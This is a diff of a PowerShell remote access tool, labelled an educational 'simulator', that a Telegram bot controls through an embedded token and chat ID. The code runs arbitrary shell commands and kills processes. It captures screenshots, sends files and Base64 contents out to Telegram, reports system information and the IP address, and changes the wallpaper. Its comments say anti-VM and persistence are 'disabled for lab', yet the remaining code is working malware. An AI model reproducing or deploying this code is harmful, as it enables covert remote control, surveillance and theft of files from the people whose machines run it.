@@ -4,14 +4,16 @@
 
 $token = "9131199200:AAEQjnZ8SwI7UyEhC530WinVGCmJszvIwnA"
 $chatId = "8539529261"
-$offset = 0
+$offsetFile = "$env:TEMP\telegram_offset.txt"
 
-# --- 1. Anti-VM Check (disabled for lab) ---
-# (تم تعطيل فحص VM مؤقتاً للمختبر)
+if (Test-Path $offsetFile) {
+    $offset = [int](Get-Content $offsetFile -ErrorAction SilentlyContinue)
+} else {
+    $offset = 0
+}
 
-# --- 2. Persistence (disabled for lab) ---
+# --- Anti-VM disabled for lab ---
 
-# --- 3. Function: Send Message to Telegram ---
 function Send-TelegramMessage {
     param([string]$text)
     try {
@@ -19,7 +21,46 @@ function Send-TelegramMessage {
     } catch {}
 }
 
-# --- 4. Main Loop: Polling ---
+function Send-TelegramPhoto {
+    param([string]$filePath, [string]$caption)
+    if (Test-Path $filePath) {
+        try {
+            Invoke-RestMethod -Uri "https://api.telegram.org/bot$token/sendPhoto" -Method Post -Form @{
+                chat_id = $chatId
+                caption = $caption
+                photo = Get-Item $filePath
+            } | Out-Null
+        } catch {}
+    }
+}
+
+function Send-TelegramDocument {
+    param([string]$filePath, [string]$caption)
+    if (Test-Path $filePath) {
+        try {
+            Invoke-RestMethod -Uri "https://api.telegram.org/bot$token/sendDocument" -Method Post -Form @{
+                chat_id = $chatId
+                caption = $caption
+                document = Get-Item $filePath
+            } | Out-Null
+        } catch {}
+    }
+}
+
+function Capture-Screenshot {
+    Add-Type -AssemblyName System.Windows.Forms
+    Add-Type -AssemblyName System.Drawing
+    $bounds = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+    $bmp = New-Object System.Drawing.Bitmap $bounds.Width, $bounds.Height
+    $g = [System.Drawing.Graphics]::FromImage($bmp)
+    $g.CopyFromScreen($bounds.Location, [System.Drawing.Point]::Empty, $bounds.Size)
+    $path = "$env:TEMP\screenshot_$(Get-Date -Format 'yyyyMMdd_HHmmss').png"
+    $bmp.Save($path, [System.Drawing.Imaging.ImageFormat]::Png)
+    $g.Dispose()
+    $bmp.Dispose()
+    return $path
+}
+
 Start-Sleep -Seconds 3
 
 Send-TelegramMessage -text "✅ Simulator Active on $env:COMPUTERNAME`n`nUser: $env:USERNAME`nSend /help for commands."
@@ -32,6 +73,7 @@ while ($true) {
         if ($response.result) {
             foreach ($update in $response.result) {
                 $offset = $update.update_id + 1
+                Set-Content -Path $offsetFile -Value $offset -Encoding ASCII
 
                 if ($update.message -and $update.message.text) {
                     $text = $update.message.text
@@ -44,13 +86,16 @@ while ($true) {
                             $helpText = @"
 --- Available Educational Commands ---
 /whoami - Show current user
-/shell <cmd> - Execute a local command
 /ps - List running processes
+/shell <cmd> - Execute a local command
 /kill <pid> - Kill a process by ID
-/download <path> - Download file (Base64)
-/upload <path> - Upload file (Base64)
+/screenshot - Capture screenshot
+/download <path> - Send file
+/upload <path> - Read file as Base64
 /lock - Lock workstation
-/shutdown - Simulate shutdown
+/wallpaper <path> - Set wallpaper
+/msg <text> - Show message box
+/sysinfo - System information
 /exit - Disconnect and exit
 --- /end ---
 "@
@@ -69,9 +114,9 @@ while ($true) {
                             $pid = $text -replace '^/kill\s+', ''
                             try {
                                 Stop-Process -Id $pid -ErrorAction SilentlyContinue
-                                Send-TelegramMessage -text "Process $pid killed successfully."
+                                Send-TelegramMessage -text "Process $pid killed."
                             } catch {
-                                Send-TelegramMessage -text "Failed to kill process $pid. Invalid PID."
+                                Send-TelegramMessage -text "Failed to kill process $pid."
                             }
                         }
                         '^/shell\s+.+$' {
@@ -80,13 +125,21 @@ while ($true) {
                             if ($out.Length > 3000) { $out = $out.Substring(0, 3000) }
                             Send-TelegramMessage -text "Output:`n$out"
                         }
+                        '^/screenshot$' {
+                            $path = Capture-Screenshot
+                            Send-TelegramPhoto -filePath $path -caption "Screenshot from $env:COMPUTERNAME"
+                        }
                         '^/download\s+.+$' {
                             $path = $text -replace '^/download\s+', ''
                             if (Test-Path $path) {
-                                $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($path))
-                                Send-TelegramMessage -text "FILE_BASE64:`n$b64"
+                                $size = (Get-Item $path).Length
+                                if ($size -lt 5MB) {
+                                    Send-TelegramDocument -filePath $path -caption "File: $path"
+                                } else {
+                                    Send-TelegramMessage -text "File too large ($size bytes). Path: $path"
+                                }
                             } else {
-                                Send-TelegramMessage -text "Error: File not found at $path"
+                                Send-TelegramMessage -text "File not found: $path"
                             }
                         }
                         '^/upload\s+.+$' {
@@ -95,18 +148,49 @@ while ($true) {
                                 $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($path))
                                 Send-TelegramMessage -text "UPLOAD_BASE64:`n$b64"
                             } else {
-                                Send-TelegramMessage -text "Error: File not found at $path"
+                                Send-TelegramMessage -text "File not found: $path"
                             }
                         }
                         '^/lock$' {
                             rundll32.exe user32.dll,LockWorkStation
                             Send-TelegramMessage -text "Workstation locked."
                         }
-                        '^/shutdown$' {
-                            Send-TelegramMessage -text "Shutdown command initiated (Simulated for lab)."
+                        '^/wallpaper\s+.+$' {
+                            $path = $text -replace '^/wallpaper\s+', ''
+                            if (Test-Path $path) {
+                                Add-Type -AssemblyName System.Windows.Forms
+                                [System.Windows.Forms.SystemInformation]::UserInteractive | Out-Null
+                                $img = [System.Drawing.Image]::FromFile($path)
+                                $img.Save("$env:TEMP\wp.jpg")
+                                $img.Dispose()
+                                Add-Type @"
+using System.Runtime.InteropServices;
+public class Wallpaper {
+    [DllImport("user32.dll", CharSet = CharSet.Auto)]
+    public static extern int SystemParametersInfo(int uAction, int uParam, string lpvParam, int fuWinIni);
+}
+"@
+                                [Wallpaper]::SystemParametersInfo(20, 0, "$env:TEMP\wp.jpg", 0x01 -bor 0x02)
+                                Send-TelegramMessage -text "Wallpaper set."
+                            } else {
+                                Send-TelegramMessage -text "Image not found: $path"
+                            }
+                        }
+                        '^/msg\s+.+$' {
+                            $msg = $text -replace '^/msg\s+', ''
+                            Add-Type -AssemblyName System.Windows.Forms
+                            [System.Windows.Forms.MessageBox]::Show($msg, "System Message")
+                            Send-TelegramMessage -text "Message box shown."
+                        }
+                        '^/sysinfo$' {
+                            $cpu = (Get-CimInstance Win32_Processor | Measure-Object -Property LoadPercentage -Average).Average
+                            $ram = [math]::Round((Get-CimInstance Win32_OperatingSystem).TotalVisibleMemorySize / 1MB, 2)
+                            $disk = Get-PSDrive C
+                            $info = "CPU: $cpu%`nRAM: $ram GB`nDisk Free: $([math]::Round($disk.Free/1GB,2)) GB`nIP: $((Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notlike '*Loopback*'} | Select-Object -First 1).IPAddress)"
+                            Send-TelegramMessage -text $info
                         }
                         '^/exit$' {
-                            Send-TelegramMessage -text "Disconnect simulator... Goodbye!"
+                            Send-TelegramMessage -text "Disconnect... Goodbye!"
                             break
                         }
                     }
